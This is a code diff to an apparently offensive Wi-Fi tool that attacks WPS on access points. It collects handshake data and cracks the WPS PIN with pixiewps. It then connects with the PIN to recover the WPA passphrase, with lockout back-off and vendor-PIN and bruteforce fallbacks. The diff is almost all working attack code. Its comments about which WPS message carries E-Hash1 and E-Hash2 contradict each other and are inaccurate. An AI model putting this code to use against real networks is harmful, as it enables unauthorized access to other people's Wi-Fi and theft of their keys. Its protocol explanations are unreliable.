@@ -4626,11 +4626,7 @@ class Companion:
                     print(f'{info} Received WSC NACK')
                     print(f'{err} Error: wrong PIN code')
             elif 'Received M2D' in line:
-                # M2D means the AP rejected enrollment (device password ID mismatch,
-                # admin lockout, or WPS 2.0 restricted mode).
                 self.connection_status.status = 'WPS_FAIL'
-                print(f'{err} Received WPS M2D -- AP denied enrollment '
-                      f'(AP may be admin-locked, WPS-disabled, or in WPS 2.0 restricted mode)')
             elif ('Enrollee Nonce' in line or 'ENonce' in line or
                   'E-Nonce' in line or 'enrollee nonce' in line.lower()):
                 val = get_hex(line)
@@ -4751,8 +4747,6 @@ class Companion:
             elif ('Version2' in line or 'WPS 2.0' in line or
                   'wps_version_2' in line.lower() or 'version: 0x20' in line.lower()):
                 self.pixie_creds.wps2 = True
-                if pixiemode:
-                    print(f'{info} WPS 2.0 AP detected -- extended field collection active')
             elif 'Network Key' in line and 'hexdump' in line:
                 self.connection_status.status = 'GOT_PSK'
                 raw_hex = get_hex(line)
@@ -4793,16 +4787,7 @@ class Companion:
             wait = self.connection_status.lock_wait or 60
             self.connection_status.lock_wait = min(wait * 2, 600)
             print(f'{warn} WPS is locked on this AP! Backing off for {wait}s...')
-            print(f'{info} Tip: try again after lockout expires or use -K Pixie Dust mode')
-            _lock_end = time.time() + wait
-            while True:
-                _remaining = int(_lock_end - time.time())
-                if _remaining <= 0:
-                    break
-                sys.stdout.write(f'\r{warn} Resuming in {_remaining:3d}s...  ')
-                sys.stdout.flush()
-                time.sleep(min(1, _remaining))
-            print()
+            time.sleep(wait)
             self.connection_status.wps_locked = False
         elif ('WPS-FAIL' in line) and (self.connection_status.status != ''):
             if not pixiemode or self.connection_status.last_m_message >= 4:
@@ -4840,10 +4825,6 @@ class Companion:
                 print(ok + ' Associated with {}'.format(bssid))
         elif 'NL80211_CMD_DEL_STATION' in line:
             self.connection_status.del_station_count += 1
-            if self.connection_status.del_station_count == 5:
-                print(f'\n{warn} AP has sent {self.connection_status.del_station_count} '
-                      f'de-authentication events (NL80211_CMD_DEL_STATION) -- '
-                      f'rate-limiting or WPS lockout likely')
         elif 'EAPOL: txStart' in line:
             self.connection_status.status = 'eapol_start'
             print(f'{info} Sending EAPOL Start…')
@@ -5295,20 +5276,10 @@ class Companion:
 
         self._current_bssid = bssid or ''
 
-        if bssid and not pbc_mode:
-            vendor = _get_vendor(bssid)
-            vstr = f' [{vendor}]' if vendor else ''
-            print(f'{info} Target: {bssid}{vstr}')
-            if ssid:
-                print(f'{info} SSID  : {ssid}')
-
         if pixiemode and not pbc_mode:
-            pxps_ver = _check_pixiewps()
-            if pxps_ver is None:
+            if _check_pixiewps() is None:
                 print(f'{err} pixiewps not found!')
-                print(f'{info} Install: apt install pixiewps  |  pkg install pixiewps (Termux)')
                 return False
-            print(f'{info} Using: {pxps_ver}')
 
         if pbc_mode:
             self.__wps_connection(bssid, pbc_mode=pbc_mode, freq_mhz=freq_mhz)
@@ -5351,157 +5322,34 @@ class Companion:
             }
 
         elif pixiemode:
-            # -- Gate: attempt pixiewps whenever we have a usable subset of
-            # fields.  partial_ok() requires at minimum PKE + E-Hash1 +
-            # E-Hash2 -- enough for pixiewps --force to attempt a crack.
-            # got_all() is no longer the gate here; __runPixiewps already
-            # escalates to --force automatically for partial data.
             if self.pixie_creds.partial_ok():
                 pixiedust_pin = self.__runPixiewps(showpixiecmd, pixieforce)
                 if pixiedust_pin:
-                    # BUG FIX: many APs enter a short WPS rate-limit window after a
-                    # WPS_FAIL (the pixie-dust collection attempt).  Retrying with the
-                    # cracked PIN immediately causes the AP to reject it -- the "common
-                    # 90% error".  Add a pre-verify delay and up to 3 attempts with
-                    # exponential back-off so slow/locked APs have time to recover.
-                    _PX_WAIT_SECS = (3, 8, 15)   # delay before attempt 1, 2, 3
-                    _px_result    = None
-                    for _px_try, _px_wait in enumerate(_PX_WAIT_SECS):
-                        if _px_try == 0:
-                            print(f'{info} Pixie Dust PIN: {pixiedust_pin} - '
-                                  f'waiting {_px_wait}s for AP rate-limit to clear...')
-                        else:
-                            print(f'{warn} PIN verify attempt {_px_try + 1}/3 failed - '
-                                  f'AP may still be rate-limiting; retrying in {_px_wait}s...')
-                        time.sleep(_px_wait)
-                        logger.debug('Pixie Dust PIN verify attempt %d/%d: bssid=%s pin=%s',
-                                     _px_try + 1, len(_PX_WAIT_SECS), bssid, pixiedust_pin)
-                        _px_result = self.single_connection(
-                            bssid, pin=pixiedust_pin, pixiemode=False,
-                            store_pin_on_fail=True, output_file=output_file,
-                            freq_mhz=freq_mhz)
-                        if _px_result:
-                            break
-                        # If the AP is signalling WPS locked, back off harder
-                        if getattr(self.connection_status, 'wps_locked', False):
-                            _lock_extra = 30
-                            print(f'{warn} AP WPS locked after PIN attempt - '
-                                  f'backing off {_lock_extra}s before next try...')
-                            time.sleep(_lock_extra)
-                    if _px_result:
-                        if self._vuln_list_file:
-                            _add_to_vuln_list(
-                                self._vuln_list_file,
-                                _get_vendor(bssid) or '',
-                                bssid,
-                                _px_result.get('essid', '') if isinstance(_px_result, dict) else '')
-                        if self._save_ap and isinstance(_px_result, dict):
-                            _s_essid = _px_result.get('essid', '')
-                            _s_psk   = _px_result.get('wpa_psk', '')
-                            if _s_essid and _s_psk:
-                                NetworkManager.save_ap(_s_essid, _s_psk,
-                                                       is_android=isAndroid())
-                    else:
-                        logger.error(
-                            'Pixie Dust PIN found (%s) but all %d verify attempts '
-                            'failed for bssid=%s - AP may be filtering WPS or '
-                            'the cracked PIN is incorrect.',
-                            pixiedust_pin, len(_PX_WAIT_SECS), bssid)
-                        print(f'\n{warn} PIN found by pixiewps but AP rejected all '
-                              f'{len(_PX_WAIT_SECS)} verify attempts.')
-                        print(f'{info} Possible causes:')
-                        print(f'{info}   * AP WPS rate-limit / lockout still active '
-                              f'(try --timeout 60 or wait longer)')
-                        print(f'{info}   * AP uses split-key WPS - run -B for full bruteforce')
-                        print(f'{info}   * Cracked PIN is wrong (stale nonce) - re-run -K for '
-                              f'a fresh handshake')
-                    return _px_result
-
-                # -- Smart auto-fallback after Pixie Dust fails ---------------
-                # Build a confidence-ordered vendor PIN list using WPSVulnEngine
-                # so OUI-matched MAC-derived algorithms are tried first, then
-                # SSID-derived hints, then OUI-static PINs, then generics.
-                # Generic algorithms (pin24/pin28/pin32) are excluded -- they
-                # are the wrong tool here; full bruteforce (-B) handles those.
-                print(f'\n{warn} Pixie Dust exhausted -- AP may not be vulnerable '
-                      f'or nonce data is stale.')
-                _GENERIC_IDS = frozenset({'pin24', 'pin28', 'pin32',
-                                          'pinEmpty', 'pinGeneric'})
-                specific_pins: List[tuple] = []
-                try:
-                    _ve   = WPSVulnEngine()
-                    _vr   = _ve.score(bssid, ssid=ssid or '')
-                    # _vr.suggested_pins is already deduplicated & ordered
-                    # Exclude universal fallback statics and the empty sentinel
-                    _seen: set = set()
-                    for _p in _vr.suggested_pins:
-                        if (not _p or _p == "''"
-                                or len(_p) != 8
-                                or _p in ('12345670', '00000000',
-                                          '11111111', '66666660', '77777770')
-                                or _p in _seen):
-                            continue
-                        _seen.add(_p)
-                        specific_pins.append((_p, 'vendor-derived'))
-                    # Supplement with raw getAll names for display
-                    _named: dict = {}
-                    try:
-                        for _item in self.generator.getAll(bssid, get_static=False):
-                            _pv = str(_item.get('pin', ''))
-                            if _pv and len(_pv) == 8:
-                                _named[_pv] = _item.get('name', 'vendor')
-                    except Exception:
-                        pass
-                    specific_pins = [
-                        (p, _named.get(p, lbl)) for p, lbl in specific_pins
-                    ]
-                except Exception:
-                    specific_pins = []
-
-                if specific_pins:
-                    print(f'{info} Falling back to {len(specific_pins)} '
-                          f'vendor-specific PIN(s) (confidence-ordered)...')
-                    for sp, sp_name in specific_pins[:15]:   # cap at 15 fast attempts
-                        print(f'{info} Trying vendor PIN [{sp_name}]: {sp}')
-                        _res = self.single_connection(
-                            bssid, ssid=ssid, pin=sp,
-                            pixiemode=False, store_pin_on_fail=False,
-                            output_file=output_file, freq_mhz=freq_mhz)
-                        if _res:
-                            return _res
-                    print(f'{info} All {len(specific_pins)} vendor PINs exhausted.')
-                else:
-                    print(f'{info} No OUI-specific PIN algorithm found - running '
-                          f'real-time vulnerability scan for next steps...')
-                    try:
-                        _fb_rva = RealTimeVulnAnalyzer()
-                        _fb_rva.analyze_and_display(bssid=bssid, ssid=ssid or '')
-                    except Exception:
-                        pass
-                print(f'{info} Options: -K (fresh handshake) | -B (full bruteforce) | '
-                      f'--timeout 60 (slower APs)')
+                    return self.single_connection(bssid, pin=pixiedust_pin, pixiemode=False,
+                                                  store_pin_on_fail=True,
+                                                  output_file=output_file, freq_mhz=freq_mhz)
+                print(f'{warn} Pixie Dust failed — this AP may not be vulnerable, or the')
+                print(f'         nonce data has expired. Re-run with -K to try a fresh session.')
                 return False
-
             else:
-                # Not even a partial data set -- pixiewps cannot help at all.
-                _missing  = self.pixie_creds.missing_critical()
-                _last_m   = self.connection_status.last_m_message
-                print(f'\n{err} Insufficient Pixie Dust data collected '
-                      f'(handshake reached M{_last_m}).')
-                if _missing:
-                    print(f'{info} Missing critical fields: {", ".join(_missing)}')
-                if _last_m < 2:
-                    # E-Hash1/E-Hash2 arrive in M2 (AP response to M1).
-                    # Not reaching M2 means the AP rejected us before the
-                    # crypto exchange started.
-                    print(f'{warn} AP did not respond past M{_last_m}. '
-                          f'E-Hash1/E-Hash2 are in M2 (AP->Enrollee).')
-                    print(f'{info} Causes: rate-limiting, WPS lockout, weak signal, '
-                          f'or WPS partially disabled.')
-                    print(f'{info} Try: move closer | wait 60s | --timeout 60 | -K again')
+                missing = []
+                if not self.pixie_creds.pke:     missing.append('PKE (AP public key)')
+                if not self.pixie_creds.pkr:     missing.append('PKR (our public key)')
+                if not self.pixie_creds.e_nonce: missing.append('E-Nonce (AP nonce)')
+                if not self.pixie_creds.authkey: missing.append('AuthKey')
+                if not self.pixie_creds.e_hash1: missing.append('E-Hash1')
+                if not self.pixie_creds.e_hash2: missing.append('E-Hash2')
+                last_m = self.connection_status.last_m_message
+                print(f'{err} Pixie Dust data incomplete — missing: {", ".join(missing)}')
+                if last_m < 4:
+                    print(f'{warn} Handshake only reached M{last_m}. '
+                          f'E-Hash1/E-Hash2 are sent by the AP in M4 — '
+                          f'the exchange must progress to at least M4 for Pixie Dust to work.')
+                    print(f'{info} Possible causes: AP rate-limiting WPS, weak signal, or '
+                          f'AP already locked. Try moving closer or waiting before retrying.')
                 else:
-                    print(f'{info} Run with -v to see full wpa_supplicant output.')
-                    print(f'{info} Re-run with -K to collect a fresh handshake.')
+                    print(f'{info} Handshake reached M{last_m}. Run with -v to see raw '
+                          f'wpa_supplicant output and verify the missing fields were transmitted.')
                 return False
         else:
             if store_pin_on_fail:
